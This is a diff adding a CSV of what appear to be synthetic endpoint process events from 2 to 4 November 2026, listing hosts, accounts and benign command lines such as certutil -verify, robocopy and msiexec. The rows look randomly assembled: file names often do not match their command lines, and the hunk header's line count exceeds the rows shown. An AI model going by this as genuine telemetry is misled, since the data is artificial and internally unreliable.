@@ -1,0 +1,907 @@
+TimeGenerated,ReportId,DeviceName,AccountName,FileName,ProcessCommandLine,InitiatingProcessFileName
+2026-11-02T00:22:34Z,e526fadd30,WS-06,gray.s,chrome.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-02T00:51:23Z,ed4d80262f,WS-10,casey.t,certutil.exe,svchost -k netsvcs,explorer.exe
+2026-11-02T01:24:21Z,be33c02167,WS-18,casey.t,msiexec.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-02T01:32:35Z,0b487ef9c0,WS-09,jules.n,certutil.exe,chrome --type=renderer,explorer.exe
+2026-11-02T01:36:58Z,70e57d5ed8,WS-13,harper.l,outlook.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-02T01:37:10Z,b42a3cfa4c,WS-01,avery.k,certutil.exe,chrome --type=renderer,services.exe
+2026-11-02T01:43:02Z,9a423bf711,WS-03,casey.t,chrome.exe,svchost -k netsvcs,cmd.exe
+2026-11-02T01:51:52Z,c184d5a960,WS-11,kai.o,chrome.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-02T01:54:06Z,e265684ded,WS-20,jules.n,msiexec.exe,chrome --type=renderer,services.exe
+2026-11-02T02:14:47Z,2caea4f825,WS-19,casey.t,certutil.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-02T02:28:45Z,8550daf37d,WS-20,devon.r,robocopy.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-02T02:30:45Z,aaa7afe170,WS-14,blake.m,robocopy.exe,chrome --type=renderer,services.exe
+2026-11-02T02:33:45Z,0b79b2216c,WS-17,casey.t,svchost.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-02T02:53:33Z,bfa3568066,WS-07,ellis.p,outlook.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-02T02:54:25Z,57943f5bc1,FS-01,ellis.p,svchost.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-02T02:58:50Z,58bcbb31f8,SQL-01,harper.l,robocopy.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-02T03:04:08Z,09d3538615,WS-08,jules.n,chrome.exe,chrome --type=renderer,services.exe
+2026-11-02T03:09:55Z,76f4dca118,WS-01,devon.r,robocopy.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-02T03:48:54Z,9b39851d08,WS-17,kai.o,outlook.exe,svchost -k netsvcs,explorer.exe
+2026-11-02T04:13:13Z,73a6b0d2c6,WS-19,indy.b,certutil.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-02T04:48:34Z,867d9afb49,WS-03,harper.l,msiexec.exe,chrome --type=renderer,services.exe
+2026-11-02T05:27:47Z,150cdb0f09,WS-06,blake.m,robocopy.exe,chrome --type=renderer,explorer.exe
+2026-11-02T05:33:40Z,ec872e883d,WS-14,gray.s,svchost.exe,svchost -k netsvcs,services.exe
+2026-11-02T06:19:42Z,144df6c5a0,WS-20,kai.o,excel.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-02T06:53:05Z,ad637fffe1,WS-16,blake.m,chrome.exe,svchost -k netsvcs,cmd.exe
+2026-11-02T06:55:25Z,dc8cc9ae1c,WS-01,casey.t,svchost.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-02T07:12:10Z,67c728d912,WS-05,indy.b,robocopy.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-02T07:13:48Z,f75e1b78d1,WS-19,ellis.p,robocopy.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-02T07:18:23Z,8b38068c26,WS-12,avery.k,robocopy.exe,chrome --type=renderer,services.exe
+2026-11-02T07:19:22Z,2648d5ba47,WS-17,devon.r,certutil.exe,svchost -k netsvcs,explorer.exe
+2026-11-02T07:41:52Z,edda3fa15c,WS-10,kai.o,outlook.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-02T07:54:57Z,b94d2f71f4,WS-17,jules.n,certutil.exe,svchost -k netsvcs,services.exe
+2026-11-02T08:15:44Z,50dab69c2c,WS-18,blake.m,chrome.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-02T08:38:09Z,1c3a308d27,APP-01,indy.b,robocopy.exe,chrome --type=renderer,explorer.exe
+2026-11-02T08:45:16Z,10d667329b,WS-05,avery.k,certutil.exe,svchost -k netsvcs,services.exe
+2026-11-02T08:48:04Z,fe7f78596a,WS-14,indy.b,chrome.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-02T08:53:24Z,63f28805a0,WS-19,devon.r,svchost.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-02T08:53:58Z,8cd01390b3,WS-03,devon.r,robocopy.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-02T09:00:16Z,71e0d0592c,WS-06,blake.m,outlook.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-02T09:02:26Z,676a3c4c3e,DISPATCH-01,ellis.p,robocopy.exe,svchost -k netsvcs,cmd.exe
+2026-11-02T09:23:46Z,84cf37d5ae,WS-16,casey.t,excel.exe,svchost -k netsvcs,cmd.exe
+2026-11-02T09:26:52Z,a36377cd49,WS-19,casey.t,certutil.exe,svchost -k netsvcs,cmd.exe
+2026-11-02T09:46:35Z,153619c837,WS-12,ellis.p,robocopy.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-02T09:49:03Z,05ef360f94,WS-12,gray.s,msiexec.exe,chrome --type=renderer,cmd.exe
+2026-11-02T09:55:23Z,ed789037bc,WS-01,ellis.p,excel.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-02T10:03:06Z,6bb92dfebc,WS-02,harper.l,certutil.exe,svchost -k netsvcs,explorer.exe
+2026-11-02T10:05:48Z,33a5bbef65,WS-01,harper.l,robocopy.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-02T10:32:33Z,93ef94feb3,WS-10,indy.b,robocopy.exe,svchost -k netsvcs,services.exe
+2026-11-02T10:37:28Z,8a3d80c612,APP-01,devon.r,certutil.exe,svchost -k netsvcs,services.exe
+2026-11-02T11:16:19Z,0cc8081641,SQL-01,blake.m,svchost.exe,chrome --type=renderer,cmd.exe
+2026-11-02T11:25:28Z,d465a6e256,WS-11,gray.s,certutil.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-02T11:42:36Z,fb81f4c5b9,WS-14,avery.k,svchost.exe,chrome --type=renderer,services.exe
+2026-11-02T12:08:01Z,6586ad218a,WS-05,lane.d,robocopy.exe,chrome --type=renderer,explorer.exe
+2026-11-02T12:26:44Z,b80f01dff6,WS-11,finley.w,robocopy.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-02T13:16:13Z,aca826549a,DISPATCH-02,kai.o,outlook.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-02T13:19:16Z,3180817fd4,APP-01,gray.s,chrome.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-02T13:38:24Z,5dce5bf039,WS-10,jules.n,msiexec.exe,svchost -k netsvcs,cmd.exe
+2026-11-02T13:41:33Z,b7f65f674f,WS-07,devon.r,svchost.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-02T14:06:51Z,e19e47310c,WS-03,avery.k,svchost.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-02T14:35:09Z,1c7b1ae124,WS-17,blake.m,robocopy.exe,chrome --type=renderer,cmd.exe
+2026-11-02T14:41:10Z,2fd8061740,WS-04,harper.l,certutil.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-02T14:56:53Z,4a3e7cbad7,WS-20,avery.k,certutil.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-02T15:08:26Z,33c2a3a25d,WS-14,jules.n,certutil.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-02T15:08:38Z,2076ec4039,SQL-01,blake.m,outlook.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-02T15:19:40Z,7acb18efa9,WS-01,blake.m,chrome.exe,svchost -k netsvcs,cmd.exe
+2026-11-02T15:22:15Z,5f30625957,WS-13,lane.d,excel.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-02T15:23:36Z,07b0fb0ed5,WS-05,harper.l,excel.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-02T15:37:58Z,b7c2a1d1ac,WS-19,kai.o,robocopy.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-02T16:07:21Z,926462a600,WS-14,gray.s,outlook.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-02T16:10:18Z,94da542357,WS-10,blake.m,outlook.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-02T16:18:24Z,d00bba48c1,WS-16,finley.w,excel.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-02T16:26:36Z,9861857890,WS-19,devon.r,msiexec.exe,chrome --type=renderer,cmd.exe
+2026-11-02T16:29:52Z,d10363c3de,FS-01,gray.s,excel.exe,svchost -k netsvcs,explorer.exe
+2026-11-02T16:54:14Z,03797621f1,WS-06,casey.t,svchost.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-02T16:58:30Z,17cbdfc1e3,WS-07,gray.s,robocopy.exe,svchost -k netsvcs,explorer.exe
+2026-11-02T17:02:12Z,5eea6ee2af,DISPATCH-01,gray.s,outlook.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-02T17:26:17Z,25f265c32e,APP-01,ellis.p,msiexec.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-02T17:31:24Z,8902047905,WS-15,kai.o,robocopy.exe,svchost -k netsvcs,explorer.exe
+2026-11-02T17:50:09Z,f6d88198fd,WS-19,avery.k,outlook.exe,chrome --type=renderer,services.exe
+2026-11-02T18:02:22Z,4141c7c928,WS-07,casey.t,msiexec.exe,svchost -k netsvcs,services.exe
+2026-11-02T18:06:04Z,2ac17a1052,WS-18,avery.k,svchost.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-02T18:10:42Z,bad15f7fa1,DISPATCH-02,jules.n,excel.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-02T18:37:47Z,68791874c1,WS-10,blake.m,chrome.exe,svchost -k netsvcs,cmd.exe
+2026-11-02T18:37:54Z,e342591a02,WS-05,jules.n,outlook.exe,chrome --type=renderer,cmd.exe
+2026-11-02T18:39:33Z,cfbf924c60,WS-06,jules.n,robocopy.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-02T18:44:44Z,cc08bc8178,WS-16,avery.k,msiexec.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-02T19:00:09Z,7c96fad227,WS-01,kai.o,svchost.exe,chrome --type=renderer,services.exe
+2026-11-02T19:18:11Z,6e0eb04ef0,SQL-01,indy.b,robocopy.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-02T19:24:05Z,51452f8b16,WS-09,kai.o,excel.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-02T19:25:22Z,fdfe69cb32,WS-02,indy.b,robocopy.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-02T19:38:06Z,f2fa6afcaf,WS-12,harper.l,outlook.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-02T19:48:03Z,e820a48dd0,WS-06,indy.b,robocopy.exe,svchost -k netsvcs,cmd.exe
+2026-11-02T19:55:13Z,10cf4a790f,WS-15,lane.d,msiexec.exe,chrome --type=renderer,services.exe
+2026-11-02T20:02:46Z,10256595fb,WS-05,casey.t,chrome.exe,chrome --type=renderer,cmd.exe
+2026-11-02T20:05:17Z,0c1608a9eb,DISPATCH-01,indy.b,msiexec.exe,svchost -k netsvcs,cmd.exe
+2026-11-02T20:05:57Z,9a6afe2aac,WS-18,blake.m,outlook.exe,chrome --type=renderer,explorer.exe
+2026-11-02T20:17:45Z,062dc5c0ca,WS-05,lane.d,certutil.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-02T20:24:30Z,0aeb90a314,WS-10,blake.m,outlook.exe,chrome --type=renderer,services.exe
+2026-11-02T20:28:07Z,3ed6a26422,WS-13,blake.m,svchost.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-02T20:39:14Z,f23d1e4af6,WS-04,blake.m,msiexec.exe,svchost -k netsvcs,explorer.exe
+2026-11-02T20:41:46Z,7ec07b6487,APP-01,ellis.p,excel.exe,svchost -k netsvcs,cmd.exe
+2026-11-02T20:49:43Z,0d2ce2c5f5,WS-20,kai.o,robocopy.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-02T21:06:32Z,0d00fe146d,WS-12,jules.n,chrome.exe,chrome --type=renderer,explorer.exe
+2026-11-02T21:17:30Z,2cf403b035,WS-14,finley.w,excel.exe,svchost -k netsvcs,services.exe
+2026-11-02T21:52:06Z,288f3b0958,WS-01,jules.n,excel.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-02T22:07:05Z,ad4f489c4a,WS-07,blake.m,certutil.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-02T22:22:36Z,99ad1b48e7,APP-01,lane.d,certutil.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-02T22:48:11Z,bd9d8ec694,WS-13,lane.d,excel.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-02T23:05:07Z,4b63cbe029,WS-04,jules.n,robocopy.exe,svchost -k netsvcs,services.exe
+2026-11-02T23:21:13Z,992fa34975,DISPATCH-02,blake.m,robocopy.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-02T23:43:56Z,393cad0a15,WS-09,avery.k,chrome.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-03T00:43:36Z,ae73c74176,SQL-01,kai.o,msiexec.exe,chrome --type=renderer,explorer.exe
+2026-11-03T00:49:42Z,4924e4d8b1,WS-16,avery.k,msiexec.exe,chrome --type=renderer,services.exe
+2026-11-03T01:09:44Z,d35cef0dc3,WS-18,devon.r,robocopy.exe,svchost -k netsvcs,services.exe
+2026-11-03T01:13:41Z,54afa82916,WS-07,lane.d,excel.exe,chrome --type=renderer,explorer.exe
+2026-11-03T01:38:58Z,5844f437b3,WS-10,ellis.p,certutil.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T01:40:51Z,ceaec3e5b1,WS-07,kai.o,msiexec.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T01:42:40Z,30cbd40f6f,WS-18,ellis.p,svchost.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-03T01:45:52Z,1ef6c54ebd,WS-18,indy.b,excel.exe,svchost -k netsvcs,services.exe
+2026-11-03T01:59:29Z,6bdfe06584,WS-10,gray.s,outlook.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T02:09:30Z,e04a1d2962,WS-12,blake.m,outlook.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-03T02:09:30Z,d8c3ece951,WS-06,jules.n,excel.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-03T02:35:54Z,65905d3c15,WS-19,avery.k,outlook.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-03T02:39:07Z,64a65b06b0,FS-01,kai.o,excel.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-03T02:43:03Z,ed1cf94b32,FS-01,avery.k,certutil.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T02:55:28Z,c060703d86,WS-17,harper.l,svchost.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-03T02:58:41Z,60791e5144,WS-14,jules.n,excel.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T03:05:03Z,a7d2863da7,WS-06,finley.w,excel.exe,svchost -k netsvcs,services.exe
+2026-11-03T03:11:04Z,5ff7a3384b,WS-10,casey.t,excel.exe,svchost -k netsvcs,explorer.exe
+2026-11-03T03:12:43Z,1e7b1f2d50,WS-09,avery.k,chrome.exe,chrome --type=renderer,services.exe
+2026-11-03T03:35:14Z,345acd099a,WS-20,indy.b,excel.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-03T03:38:54Z,54112e17d6,APP-01,finley.w,msiexec.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-03T04:19:45Z,b6180d71ee,WS-15,blake.m,outlook.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T04:35:34Z,9650de0943,WS-20,casey.t,msiexec.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-03T04:50:21Z,f4de51cd9d,WS-07,casey.t,chrome.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T04:59:39Z,ec2d930e69,WS-08,indy.b,svchost.exe,svchost -k netsvcs,explorer.exe
+2026-11-03T05:03:46Z,d93bbac714,WS-14,ellis.p,msiexec.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-03T05:08:57Z,284ede9c5e,DISPATCH-03,devon.r,msiexec.exe,svchost -k netsvcs,services.exe
+2026-11-03T05:19:21Z,0fdf9db6c6,FS-01,gray.s,excel.exe,svchost -k netsvcs,services.exe
+2026-11-03T05:31:58Z,9777e6f66f,WS-17,jules.n,svchost.exe,chrome --type=renderer,services.exe
+2026-11-03T05:32:46Z,7bd44e9df7,WS-19,jules.n,msiexec.exe,chrome --type=renderer,services.exe
+2026-11-03T05:40:35Z,3166cca8a3,WS-20,finley.w,robocopy.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-03T05:49:07Z,2fde88393e,DISPATCH-03,blake.m,chrome.exe,svchost -k netsvcs,explorer.exe
+2026-11-03T05:55:40Z,cea05fbc32,WS-10,harper.l,svchost.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-03T05:59:53Z,620dad43af,WS-20,indy.b,svchost.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T06:08:18Z,b9d07288c9,WS-15,harper.l,excel.exe,chrome --type=renderer,cmd.exe
+2026-11-03T06:12:31Z,4fdccf2334,FS-01,jules.n,excel.exe,chrome --type=renderer,services.exe
+2026-11-03T07:08:53Z,c1633153f6,WS-19,kai.o,svchost.exe,chrome --type=renderer,explorer.exe
+2026-11-03T07:10:30Z,ef7068f97a,WS-20,kai.o,excel.exe,svchost -k netsvcs,explorer.exe
+2026-11-03T07:16:59Z,359a325be8,APP-01,ellis.p,robocopy.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T07:43:50Z,470096ed52,DISPATCH-02,indy.b,robocopy.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T07:44:04Z,fa452a1036,SQL-01,finley.w,excel.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-03T07:47:35Z,c17ed5e8ae,WS-09,jules.n,robocopy.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-03T08:06:05Z,436416dca0,WS-07,lane.d,chrome.exe,chrome --type=renderer,cmd.exe
+2026-11-03T08:15:32Z,4355549d3a,WS-14,avery.k,certutil.exe,svchost -k netsvcs,explorer.exe
+2026-11-03T08:40:50Z,fa6eeecdc0,DISPATCH-03,avery.k,chrome.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-03T08:45:27Z,ad487f35cb,WS-17,kai.o,robocopy.exe,svchost -k netsvcs,explorer.exe
+2026-11-03T08:52:34Z,85cc9a6816,WS-18,gray.s,chrome.exe,chrome --type=renderer,explorer.exe
+2026-11-03T09:00:38Z,60130b41c2,WS-10,ellis.p,svchost.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T09:25:32Z,091a1d612c,FS-01,harper.l,svchost.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-03T09:39:06Z,44ec061d15,WS-04,lane.d,msiexec.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-03T09:45:21Z,4d4a65b915,WS-13,avery.k,msiexec.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-03T10:05:45Z,62ebd7b9ff,WS-17,jules.n,robocopy.exe,svchost -k netsvcs,explorer.exe
+2026-11-03T10:07:55Z,7849c7c5ce,WS-19,harper.l,excel.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-03T10:08:10Z,cdedce944a,WS-02,casey.t,outlook.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-03T10:11:58Z,4a8df3cb4b,WS-09,avery.k,certutil.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T10:23:29Z,05c9b4c474,WS-18,kai.o,msiexec.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-03T10:53:03Z,a0f08d5031,WS-12,gray.s,msiexec.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-03T11:01:54Z,d131c41890,WS-14,harper.l,excel.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-03T11:01:56Z,e051251fd4,FS-01,finley.w,msiexec.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T11:05:46Z,4488e4f46e,WS-19,kai.o,certutil.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T11:06:31Z,334c8eea8e,WS-10,lane.d,chrome.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-03T11:11:12Z,9adcc75035,WS-20,kai.o,chrome.exe,svchost -k netsvcs,explorer.exe
+2026-11-03T11:34:25Z,cdd15e8f39,WS-17,jules.n,chrome.exe,chrome --type=renderer,cmd.exe
+2026-11-03T11:34:34Z,7bfd76d348,FS-01,ellis.p,robocopy.exe,svchost -k netsvcs,cmd.exe
+2026-11-03T11:39:06Z,2dacf6338e,WS-09,lane.d,robocopy.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T11:46:54Z,5ca5e2455e,WS-11,finley.w,chrome.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-03T11:56:54Z,75b75ad0bc,WS-18,kai.o,certutil.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-03T12:08:58Z,a633eb0df2,WS-10,finley.w,outlook.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-03T12:19:18Z,eb4751e52f,WS-19,harper.l,svchost.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-03T12:19:56Z,0e995755f4,WS-03,ellis.p,excel.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T12:38:40Z,afe99aeb0b,WS-19,ellis.p,outlook.exe,svchost -k netsvcs,cmd.exe
+2026-11-03T12:42:33Z,7aa7783d8e,WS-02,devon.r,chrome.exe,chrome --type=renderer,services.exe
+2026-11-03T13:03:09Z,f7e3f665dd,WS-10,jules.n,excel.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T13:17:49Z,a9209443a9,WS-15,jules.n,svchost.exe,chrome --type=renderer,cmd.exe
+2026-11-03T13:42:09Z,56d5d40647,WS-01,ellis.p,chrome.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-03T13:46:33Z,e4c8e17eea,WS-13,blake.m,certutil.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T13:56:15Z,ecbd3ac8b3,WS-09,kai.o,certutil.exe,svchost -k netsvcs,services.exe
+2026-11-03T14:02:38Z,737cc7a4f3,WS-01,avery.k,certutil.exe,svchost -k netsvcs,explorer.exe
+2026-11-03T14:05:17Z,6945df2976,APP-01,devon.r,msiexec.exe,chrome --type=renderer,explorer.exe
+2026-11-03T14:24:01Z,bc282e6fb6,WS-02,lane.d,excel.exe,chrome --type=renderer,explorer.exe
+2026-11-03T14:40:29Z,4edb72d5b4,WS-10,avery.k,excel.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T15:00:02Z,3b9a40f838,WS-12,finley.w,chrome.exe,msiexec /i patch.msi /qn,cmd.exe
+2026-11-03T15:41:33Z,833b45aeee,WS-09,finley.w,outlook.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T15:56:52Z,9496a6132f,WS-15,harper.l,robocopy.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T15:59:25Z,fecc35d3cd,FS-01,indy.b,outlook.exe,svchost -k netsvcs,cmd.exe
+2026-11-03T16:19:22Z,34f37011ff,WS-02,casey.t,certutil.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-03T16:23:54Z,444303f248,WS-04,kai.o,certutil.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-03T16:57:24Z,1289df5add,WS-07,harper.l,outlook.exe,chrome --type=renderer,cmd.exe
+2026-11-03T17:06:21Z,2ff01ecc57,SQL-01,casey.t,outlook.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-03T17:25:06Z,787ba16904,WS-16,jules.n,certutil.exe,svchost -k netsvcs,cmd.exe
+2026-11-03T17:27:00Z,ac0ac36ce0,WS-14,lane.d,chrome.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-03T17:34:26Z,c46af14da2,WS-02,lane.d,excel.exe,svchost -k netsvcs,cmd.exe
+2026-11-03T17:48:36Z,d4f4e9b939,WS-09,ellis.p,outlook.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-03T18:58:51Z,a020dabed4,WS-11,gray.s,chrome.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-03T19:12:22Z,14af6b73d1,DISPATCH-02,avery.k,chrome.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-03T19:26:50Z,cbc04885b0,DISPATCH-03,blake.m,svchost.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-03T19:45:37Z,f7d15693c3,WS-16,casey.t,robocopy.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-03T19:47:49Z,234347aa0a,WS-18,kai.o,chrome.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-03T19:49:25Z,050e79bc9d,WS-15,lane.d,excel.exe,chrome --type=renderer,explorer.exe
+2026-11-03T20:08:35Z,9a2a6638d4,WS-05,avery.k,excel.exe,chrome --type=renderer,cmd.exe
+2026-11-03T20:18:24Z,303577a228,WS-14,kai.o,svchost.exe,svchost -k netsvcs,explorer.exe
+2026-11-03T20:38:23Z,a4c4d699ee,WS-04,indy.b,certutil.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-03T20:42:48Z,556b400dd3,DISPATCH-02,jules.n,excel.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T20:52:15Z,57812a7a10,SQL-01,devon.r,chrome.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T20:52:27Z,23a7a4e571,DISPATCH-03,casey.t,svchost.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-03T20:54:03Z,b033b3c08f,WS-17,jules.n,certutil.exe,msiexec /i patch.msi /qn,explorer.exe
+2026-11-03T21:08:00Z,79fcfa07ef,WS-02,jules.n,excel.exe,chrome --type=renderer,cmd.exe
+2026-11-03T21:08:04Z,7fbf7b176a,WS-05,casey.t,robocopy.exe,chrome --type=renderer,services.exe
+2026-11-03T21:13:21Z,4bda576e1e,WS-17,indy.b,robocopy.exe,chrome --type=renderer,explorer.exe
+2026-11-03T21:31:05Z,2695742010,WS-16,devon.r,robocopy.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-03T21:43:03Z,244fd5f6ec,WS-18,blake.m,outlook.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-03T22:09:08Z,e75606f10a,WS-12,lane.d,certutil.exe,msiexec /i patch.msi /qn,services.exe
+2026-11-03T22:15:57Z,29ce806f3d,WS-01,lane.d,svchost.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-03T22:35:36Z,b6755db252,SQL-01,ellis.p,outlook.exe,certutil -verify C:\certs\site.cer,explorer.exe
+2026-11-03T22:43:17Z,fe06181734,WS-03,indy.b,certutil.exe,chrome --type=renderer,services.exe
+2026-11-03T22:52:13Z,6b0f70c83a,APP-01,avery.k,certutil.exe,chrome --type=renderer,cmd.exe
+2026-11-03T22:57:36Z,ba25f37802,WS-13,lane.d,svchost.exe,certutil -verify C:\certs\site.cer,cmd.exe
+2026-11-03T23:44:10Z,9aab42b3f9,WS-08,gray.s,svchost.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-04T00:01:52Z,22859fe364,FS-01,lane.d,robocopy.exe,chrome --type=renderer,services.exe
+2026-11-04T00:06:42Z,21a2787fbd,WS-17,devon.r,chrome.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-04T00:51:21Z,5df77d149e,WS-09,harper.l,svchost.exe,chrome --type=renderer,services.exe
+2026-11-04T00:59:26Z,cb4aba53ed,FS-01,harper.l,outlook.exe,chrome --type=renderer,services.exe
+2026-11-04T01:35:46Z,9bdf4b73b1,WS-05,avery.k,certutil.exe,robocopy C:\x \\fs-01\x,cmd.exe
+2026-11-04T01:44:19Z,8ff216c18b,WS-01,gray.s,msiexec.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-04T01:56:07Z,b499649055,WS-20,lane.d,outlook.exe,chrome --type=renderer,cmd.exe
+2026-11-04T02:13:52Z,60ea70feae,WS-03,avery.k,excel.exe,certutil -verify C:\certs\site.cer,services.exe
+2026-11-04T03:03:18Z,8255317998,APP-01,harper.l,msiexec.exe,robocopy C:\x \\fs-01\x,explorer.exe
+2026-11-04T03:12:06Z,e45f1684b7,WS-10,ellis.p,chrome.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-04T03:55:34Z,22ff8867c5,WS-11,ellis.p,chrome.exe,robocopy C:\x \\fs-01\x,services.exe
+2026-11-04T04:48:54Z,3be9842ef0,APP-01,ellis.p,excel.exe,chrome --type=renderer,explorer.exe
+2026-11-04T04:59:21Z,9ba85d2b78,WS-08,indy.b,outlook.exe,robocopy C:\x \\fs-01\x,cmd.exe
